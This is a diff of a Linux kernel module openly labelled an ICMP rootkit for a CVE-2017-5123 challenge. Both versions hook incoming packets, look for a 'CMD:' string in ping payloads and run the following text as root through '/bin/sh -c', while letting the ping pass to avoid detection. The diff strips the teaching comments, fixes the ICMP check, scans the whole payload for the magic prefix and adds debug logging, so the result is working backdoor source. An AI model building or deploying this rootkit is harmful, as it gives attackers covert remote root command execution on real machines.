@@ -8,173 +8,149 @@
  * Part of CVE-2017-5123 challenge - for educational purposes only.
  */
 
-/* ============================================================
- * SECTION 1: HEADERS & IMPORTS
- * These are kernel library files we need, like #include in C
- * ============================================================ */
+#include <linux/module.h>
+#include <linux/kernel.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter_ipv4.h>
+#include <linux/ip.h>
+#include <linux/icmp.h>
+#include <linux/skbuff.h>
+#include <linux/init.h>
 
-#include <linux/module.h>       /* Core LKM functions: module_init, module_exit */
-#include <linux/kernel.h>       /* Kernel logging: printk() */
-#include <linux/netfilter.h>    /* Netfilter framework: nf_hook_ops */
-#include <linux/netfilter_ipv4.h> /* IPv4 hook points: NF_INET_PRE_ROUTING */
-#include <linux/ip.h>           /* IP packet structure: iphdr */
-#include <linux/icmp.h>         /* ICMP packet structure: icmphdr */
-#include <linux/skbuff.h>       /* Socket buffer (packet container): sk_buff */
+MODULE_LICENSE("GPL");
+MODULE_AUTHOR("Yahya");
+MODULE_DESCRIPTION("ICMP Rootkit - Educational purposes only");
 
-/* ============================================================
- * SECTION 2: MODULE METADATA
- * Information about this kernel module
- * ============================================================ */
+#define MAGIC_CMD "CMD:"
+#define MAGIC_LEN 4
 
-MODULE_LICENSE("GPL");                      /* Required license for kernel modules */
-MODULE_AUTHOR("Student");                   /* Author name */
-MODULE_DESCRIPTION("ICMP Rootkit - Educational purposes only"); /* Description */
+static struct nf_hook_ops icmp_hook_ops;
 
-/* ============================================================
- * SECTION 3: MAGIC KEYWORD DEFINITION
- * The secret prefix the attacker puts in the ping data field
- * Example: ping data = "CMD:whoami"
- * ============================================================ */
-
-#define MAGIC_CMD "CMD:"        /* Magic prefix to identify our commands */
-#define MAGIC_LEN 4             /* Length of "CMD:" = 4 characters */
-
-/* ============================================================
- * SECTION 4: THE NETFILTER HOOK FUNCTION
- * This is the heart of the rootkit.
- * This function is called by the kernel for EVERY incoming packet.
- * ============================================================ */
-
-static unsigned int icmp_hook(
-    void *priv,                         /* Private data (unused) */
-    struct sk_buff *skb,                /* The packet (socket buffer) */
-    const struct nf_hook_state *state)  /* Hook state info */
+static unsigned int icmp_hook(void *priv,
+                              struct sk_buff *skb,
+                              const struct nf_hook_state *state)
 {
-    struct iphdr  *ip_header;   /* Pointer to IP header of packet */
-    struct icmphdr *icmp_header; /* Pointer to ICMP header of packet */
-    unsigned char *data;         /* Pointer to data field of ping */
-    int data_len;                /* Length of data field */
-    char command[256];           /* Buffer to hold extracted command */
+    struct iphdr  *ip_header;
+    struct icmphdr *icmp_header;
+    unsigned char *data;
+    int data_len;
+    char command[256];
+    int i;
 
-    /* ── Step 1: Get the IP header from the packet ── */
+    /* Debug: hook is being called */
+    printk(KERN_INFO "rootkit: hook called!\n");
+
     ip_header = ip_hdr(skb);
     if (!ip_header)
-        return NF_ACCEPT; /* Not a valid IP packet, let it pass */
+        return NF_ACCEPT;
 
-    /* ── Step 2: Check if this is an ICMP (ping) packet ── */
-    /* IP protocol number 1 = ICMP */
-    if (ip_header->protocol != ICMP_ECHO)
-        return NF_ACCEPT; /* Not ICMP, let it pass normally */
+    /* Debug: print protocol number */
+    printk(KERN_INFO "rootkit: protocol=%d\n", ip_header->protocol);
 
-    /* ── Step 3: Get the ICMP header ── */
-    icmp_header = icmp_hdr(skb);
+    /* Check if ICMP (protocol 1) */
+    if (ip_header->protocol != IPPROTO_ICMP)
+        return NF_ACCEPT;
+
+    printk(KERN_INFO "rootkit: is ICMP!\n");
+
+    /* Make sure we can access the full packet data in contiguous memory */
+    if (skb_linearize(skb) < 0)
+        return NF_ACCEPT;
+
+    /* Re-get headers after linearize (pointers may have changed) */
+    ip_header = ip_hdr(skb);
+    icmp_header = (struct icmphdr *)((unsigned char *)ip_header + ip_header->ihl * 4);
+
     if (!icmp_header)
         return NF_ACCEPT;
 
-    /* ── Step 4: Check if this is an ICMP ECHO REQUEST (ping) ── */
-    /* ICMP type 8 = Echo Request (ping) */
+    /* Debug: print ICMP type */
+    printk(KERN_INFO "rootkit: icmp type=%d\n", icmp_header->type);
+
+    /* Check if Echo Request (type 8) */
     if (icmp_header->type != ICMP_ECHO)
-        return NF_ACCEPT; /* Not a ping request, let it pass */
+        return NF_ACCEPT;
 
-    /* ── Step 5: Get the data field of the ping packet ── */
-    /* Data comes right after the ICMP header */
+    printk(KERN_INFO "rootkit: is ECHO request!\n");
+
+    /* Get data after ICMP header */
     data = (unsigned char *)icmp_header + sizeof(struct icmphdr);
+    data_len = ntohs(ip_header->tot_len) - ip_header->ihl * 4 - sizeof(struct icmphdr);
 
-    /* Calculate data length */
-    data_len = skb->len - ip_header->ihl * 4 - sizeof(struct icmphdr);
+    /* Debug: print data length */
+    printk(KERN_INFO "rootkit: data_len=%d\n", data_len);
 
-    /* Make sure there is actually data */
     if (data_len <= 0)
         return NF_ACCEPT;
 
-    /* ── Step 6: Check if data starts with our magic keyword "CMD:" ── */
-    if (data_len > MAGIC_LEN && 
-        memcmp(data, MAGIC_CMD, MAGIC_LEN) == 0) {
+    /* Debug: print first 16 bytes of data as hex */
+    printk(KERN_INFO "rootkit: first bytes: %02x %02x %02x %02x %02x %02x %02x %02x\n",
+           data[0], data[1], data[2], data[3],
+           data[4], data[5], data[6], data[7]);
 
-        /* ── Step 7: Extract the command after "CMD:" ── */
-        /* Example: data = "CMD:whoami" → command = "whoami" */
-        int cmd_len = min(data_len - MAGIC_LEN, (int)sizeof(command) - 1);
-        memcpy(command, data + MAGIC_LEN, cmd_len);
-        command[cmd_len] = '\0'; /* Null-terminate the string */
+    /* The ping -p option repeats the pattern to fill the data field.
+     * The first 8 bytes may be a timestamp, then our pattern starts.
+     * We search through ALL the data for our magic string "CMD:" */
 
-        /* Log the command to kernel log (visible via dmesg) */
-        printk(KERN_INFO "rootkit: received command: %s\n", command);
+    for (i = 0; i < data_len - MAGIC_LEN; i++) {
+        if (memcmp(data + i, MAGIC_CMD, MAGIC_LEN) == 0) {
+            /* Found CMD: at position i */
+            int cmd_len;
 
-        /* ── Step 8: Execute the command as ROOT ── */
-        /* call_usermodehelper() runs a program from kernel space as root */
-        /* We run: /bin/sh -c "<command>" */
-        {
-            char *argv[] = {
-                "/bin/sh",          /* Shell to use */
-                "-c",               /* Tell shell to run a command string */
-                command,            /* The actual command */
-                NULL                /* argv must be NULL terminated */
-            };
+            printk(KERN_INFO "rootkit: CMD found at offset %d!\n", i);
 
-            /* Minimal environment for the command */
-            char *envp[] = {
-                "HOME=/",
-                "PATH=/sbin:/bin:/usr/sbin:/usr/bin",
-                NULL
-            };
+            cmd_len = data_len - i - MAGIC_LEN;
+            if (cmd_len <= 0 || cmd_len >= (int)sizeof(command) - 1)
+                return NF_ACCEPT;
 
-            /* Execute command as root from kernel space */
-            /* UMH_WAIT_EXEC = don't wait for command to finish */
-            call_usermodehelper(argv[0], argv, envp, UMH_WAIT_EXEC);
+            memcpy(command, data + i + MAGIC_LEN, cmd_len);
+            command[cmd_len] = '\0';
+
+            /* Remove any trailing garbage or non-printable padding */
+            for (cmd_len = cmd_len - 1; cmd_len >= 0; cmd_len--) {
+                if (command[cmd_len] == '\0' ||
+                    command[cmd_len] < 0x20 ||
+                    command[cmd_len] > 0x7e) {
+                    command[cmd_len] = '\0';
+                } else {
+                    break;
+                }
+            }
+
+            printk(KERN_INFO "rootkit: executing command: %s\n", command);
+
+            /* Execute command as root using call_usermodehelper */
+            {
+                char *argv[] = {"/bin/sh", "-c", command, NULL};
+                char *envp[] = {"HOME=/", "PATH=/sbin:/bin:/usr/sbin:/usr/bin", NULL};
+                call_usermodehelper(argv[0], argv, envp, UMH_WAIT_EXEC);
+            }
+
+            return NF_ACCEPT;
         }
     }
 
-    /* Always let the ping pass normally so attacker isn't detected */
+    printk(KERN_INFO "rootkit: no CMD found in data\n");
     return NF_ACCEPT;
 }
 
-/* ============================================================
- * SECTION 5: NETFILTER HOOK CONFIGURATION
- * Tells the kernel: "call icmp_hook() for every incoming packet"
- * ============================================================ */
-
-static struct nf_hook_ops icmp_hook_ops = {
-    .hook     = icmp_hook,          /* Our hook function */
-    .pf       = PF_INET,            /* IPv4 packets */
-    .hooknum  = NF_INET_PRE_ROUTING,/* Intercept BEFORE routing decision */
-    .priority = NF_IP_PRI_FIRST,    /* Highest priority - run first */
-};
-
-/* ============================================================
- * SECTION 6: MODULE INIT FUNCTION
- * Called when: sudo insmod rootkit.ko
- * Registers our Netfilter hook with the kernel
- * ============================================================ */
-
 static int __init rootkit_init(void)
 {
-    /* Register the Netfilter hook */
+    icmp_hook_ops.hook     = icmp_hook;
+    icmp_hook_ops.pf       = PF_INET;
+    icmp_hook_ops.hooknum  = NF_INET_LOCAL_IN;
+    icmp_hook_ops.priority = NF_IP_PRI_FIRST;
+
     nf_register_net_hook(&init_net, &icmp_hook_ops);
-
-    /* Log to kernel messages (check with: dmesg) */
     printk(KERN_INFO "rootkit: module loaded, ICMP hook active\n");
-
-    return 0; /* 0 = success */
+    return 0;
 }
-
-/* ============================================================
- * SECTION 7: MODULE EXIT FUNCTION
- * Called when: sudo rmmod rootkit
- * Unregisters our Netfilter hook from the kernel
- * ============================================================ */
 
 static void __exit rootkit_exit(void)
 {
-    /* Unregister the Netfilter hook - clean up */
     nf_unregister_net_hook(&init_net, &icmp_hook_ops);
-
     printk(KERN_INFO "rootkit: module unloaded, ICMP hook removed\n");
 }
 
-/* ============================================================
- * SECTION 8: REGISTER INIT AND EXIT FUNCTIONS
- * Tells the kernel which functions to call on load/unload
- * ============================================================ */
-
-module_init(rootkit_init); /* Called on: sudo insmod rootkit.ko */
-module_exit(rootkit_exit); /* Called on: sudo rmmod rootkit      */
+module_init(rootkit_init);
+module_exit(rootkit_exit);
